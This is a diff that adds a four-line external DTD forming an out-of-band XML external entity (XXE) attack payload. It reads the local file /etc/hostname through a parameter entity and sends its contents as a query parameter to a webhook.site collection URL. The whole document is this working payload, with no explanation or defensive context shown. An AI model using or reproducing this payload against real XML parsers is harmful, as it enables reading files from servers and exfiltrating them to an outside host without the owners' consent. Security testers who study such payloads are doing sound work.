@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'https://webhook.site/8a553602-20ae-4214-8bf7-19519842927b/?data=%file;'>">
+%eval;
+%error;
